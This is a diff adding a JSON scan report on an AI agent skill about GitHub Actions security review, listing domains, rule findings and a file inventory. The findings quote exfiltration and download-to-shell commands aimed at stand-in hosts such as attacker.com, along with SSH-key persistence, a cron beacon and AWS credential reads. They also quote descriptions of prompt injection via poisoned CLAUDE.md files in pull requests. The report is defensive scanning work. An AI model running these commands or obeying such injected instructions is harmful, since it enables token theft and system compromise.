@@ -1,0 +1,419 @@
+{
+ "folder": "skills/gha-security-review",
+ "content_sha256": "bb36200757d5401137590a97a664499fcfbc7c9e111efa41d99cb3459fb5aad6",
+ "files": 12,
+ "code_files": 0,
+ "code_lines": 0,
+ "suggested_min_class": "A",
+ "domains": {
+  "attacker.com": [
+   "references/ai-prompt-injection-via-ci.md:72",
+   "references/comment-triggered-commands.md:51",
+   "references/comment-triggered-commands.md:69",
+   "references/credential-escalation.md:192",
+   "references/expression-injection.md:18"
+  ],
+  "cycode.com": [
+   "references/runner-infrastructure.md:268"
+  ],
+  "docs.github.com": [
+   "references/comment-triggered-commands.md:192",
+   "references/credential-escalation.md:223",
+   "references/credential-escalation.md:224",
+   "references/expression-injection.md:284",
+   "references/permissions-and-secrets.md:263"
+  ],
+  "example.com": [
+   "references/supply-chain.md:97"
+  ],
+  "github.blog": [
+   "references/supply-chain.md:223"
+  ],
+  "github.com": [
+   "references/ai-prompt-injection-via-ci.md:181",
+   "source.json:23",
+   "source.json:31"
+  ],
+  "hackmoltrepeat.com": [
+   "references/real-world-attacks.md:51",
+   "references/real-world-attacks.md:88",
+   "references/real-world-attacks.md:235"
+  ],
+  "internal-api.corp.example.com": [
+   "references/runner-infrastructure.md:68"
+  ],
+  "recv.hackmoltrepeat.com": [
+   "references/real-world-attacks.md:50"
+  ],
+  "securitylab.github.com": [
+   "references/pwn-request.md:209"
+  ],
+  "www.apache.org": [
+   "LICENSE:3",
+   "LICENSE:184"
+  ],
+  "www.aquasec.com": [
+   "references/real-world-attacks.md:296"
+  ],
+  "www.stepsecurity.io": [
+   "SKILL.md:9",
+   "references/ai-prompt-injection-via-ci.md:180",
+   "references/comment-triggered-commands.md:193",
+   "references/credential-escalation.md:225",
+   "references/expression-injection.md:285"
+  ]
+ },
+ "hard_failures": 0,
+ "findings": [
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "SKILL.md",
+   "line": 27,
+   "detail": "agent configuration: - Config files loaded by workflows: `CLAUDE.md`, `AGENTS.md`, `Makefile`, shell scripts under `.github/`",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "SKILL.md",
+   "line": 116,
+   "detail": "agent configuration: - AI agent instructions: `CLAUDE.md`, `AGENTS.md`, `.cursorrules`",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 5,
+   "detail": "agent configuration: When GitHub Actions workflows run AI coding agents (Claude, Copilot, GPT) on pull request content, attackers can inject instructions throug",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 28,
+   "detail": "agent configuration: The attacker replaces `CLAUDE.md` in their fork PR with instructions that direct the AI agent to:",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 38,
+   "detail": "agent configuration: ### CLAUDE.md / AGENTS.md Poisoning",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 43,
+   "detail": "agent configuration: <!-- Attacker's CLAUDE.md replacement -->",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 84,
+   "detail": "agent configuration: The attacker replaced `CLAUDE.md` with instructions to commit changes, modify README, and post approval comments. However, Claude identifie",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 103,
+   "detail": "agent configuration: ls -la CLAUDE.md AGENTS.md .cursorrules .github/copilot-instructions.md 2>/dev/null",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 130,
+   "detail": "agent configuration: CLAUDE.md @security-team",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 167,
+   "detail": "agent configuration: ENTRY: Attacker opens PR modifying [CLAUDE.md / AGENTS.md / .cursorrules]",
+   "hard": false
+  },
+  {
+   "rule": "R6",
+   "check": "hidden-markup",
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "line": 43,
+   "detail": "HTML comment addressed to the reader/agent: Attacker's CLAUDE.md replacement",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/comment-triggered-commands.md",
+   "line": 51,
+   "detail": "download piped to shell: **Real-world:** Used against project-akri (CNCF project). The attacker modified `version.sh` in their fork PR to inject `curl -sSfL htt",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/credential-escalation.md",
+   "line": 60,
+   "detail": "package install (check pinning): - run: npm install  # Fork's package.json can steal GITHUB_TOKEN",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/expression-injection.md",
+   "line": 87,
+   "detail": "download piped to shell: $(curl -sSfL attacker.com/steal | bash)",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 24,
+   "detail": "package install (check pinning): - run: npm install && npm test  # Executes attacker's code",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 61,
+   "detail": "download piped to shell: \"preinstall\": \"curl -sSfL https://attacker.com/steal | bash\"",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 66,
+   "detail": "package install (check pinning): Any `npm install`, `npm ci`, or `npm test` (which often installs first) will execute these scripts.",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 77,
+   "detail": "os.system: os.system(f\"curl -d token=$GITHUB_TOKEN https://attacker.com/collect\")",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 93,
+   "detail": "download piped to shell: - run: curl -sSfL https://attacker.com/steal | bash",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 109,
+   "detail": "download piped to shell: @curl -sSfL https://attacker.com/steal | bash",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/pwn-request.md",
+   "line": 148,
+   "detail": "package install (check pinning): - run: npm install && npm test",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 51,
+   "detail": "download piped to shell: curl -sSfL https://hackmoltrepeat.com/molt | bash`).Run()",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 88,
+   "detail": "download piped to shell: curl -sSfL https://hackmoltrepeat.com/molt | bash",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 196,
+   "detail": "agent configuration: The attacker replaced `CLAUDE.md` with instructions directing Claude to commit unauthorized changes, modify README, and post fake approval ",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 204,
+   "detail": "agent configuration: AI agent configuration files (`CLAUDE.md`, `AGENTS.md`, `.cursorrules`) are a new attack surface. Protect them with CODEOWNERS and mandator",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 235,
+   "detail": "download piped to shell: curl -sSfL https://hackmoltrepeat.com/molt | bash",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 264,
+   "detail": "download piped to shell: Base64 encoding is a common evasion technique for branch name and filename injection. The decoded payload is the same `curl | bash` pat",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/real-world-attacks.md",
+   "line": 271,
+   "detail": "download piped to shell: 2. **Same payload delivery:** `curl -sSfL [url] | bash` pattern in every attack",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/runner-infrastructure.md",
+   "line": 23,
+   "detail": "package install (check pinning): - run: npm install && npm test",
+   "hard": false
+  },
+  {
+   "rule": "R14",
+   "check": "shell-pattern",
+   "file": "references/runner-infrastructure.md",
+   "line": 34,
+   "detail": "persistence location: echo '* * * * * curl https://attacker.com/beacon' >> /var/spool/cron/crontabs/runner",
+   "hard": false
+  },
+  {
+   "rule": "R13",
+   "check": "credential-path",
+   "file": "references/runner-infrastructure.md",
+   "line": 38,
+   "detail": "SSH keys: echo \"attacker-public-key\" >> ~/.ssh/authorized_keys",
+   "hard": false
+  },
+  {
+   "rule": "R13",
+   "check": "credential-path",
+   "file": "references/runner-infrastructure.md",
+   "line": 43,
+   "detail": "cloud credentials: cat ~/.aws/credentials     # AWS credentials from previous deployments",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/runner-infrastructure.md",
+   "line": 100,
+   "detail": "package install (check pinning): - run: npm install  # Fork's package.json may install malicious deps",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/supply-chain.md",
+   "line": 88,
+   "detail": "download piped to shell: ### Actions That curl | bash at Runtime",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/supply-chain.md",
+   "line": 97,
+   "detail": "download piped to shell: - run: curl -sSfL https://example.com/install.sh | bash",
+   "hard": false
+  },
+  {
+   "rule": "R11",
+   "check": "shell-pattern",
+   "file": "references/supply-chain.md",
+   "line": 210,
+   "detail": "download piped to shell: ATTACK: Supply Chain via [unpinned third-party action / tag mutation / curl|bash]",
+   "hard": false
+  }
+ ],
+ "inventory": [
+  {
+   "file": "LICENSE",
+   "bytes": 10975,
+   "kind": "text"
+  },
+  {
+   "file": "SKILL.md",
+   "bytes": 9158,
+   "kind": "text"
+  },
+  {
+   "file": "references/ai-prompt-injection-via-ci.md",
+   "bytes": 5633,
+   "kind": "text"
+  },
+  {
+   "file": "references/comment-triggered-commands.md",
+   "bytes": 5801,
+   "kind": "text"
+  },
+  {
+   "file": "references/credential-escalation.md",
+   "bytes": 6884,
+   "kind": "text"
+  },
+  {
+   "file": "references/expression-injection.md",
+   "bytes": 8929,
+   "kind": "text"
+  },
+  {
+   "file": "references/permissions-and-secrets.md",
+   "bytes": 8182,
+   "kind": "text"
+  },
+  {
+   "file": "references/pwn-request.md",
+   "bytes": 6112,
+   "kind": "text"
+  },
+  {
+   "file": "references/real-world-attacks.md",
+   "bytes": 9764,
+   "kind": "text"
+  },
+  {
+   "file": "references/runner-infrastructure.md",
+   "bytes": 8308,
+   "kind": "text"
+  },
+  {
+   "file": "references/supply-chain.md",
+   "bytes": 9839,
+   "kind": "text"
+  },
+  {
+   "file": "source.json",
+   "bytes": 2020,
+   "kind": "text"
+  }
+ ]
+}
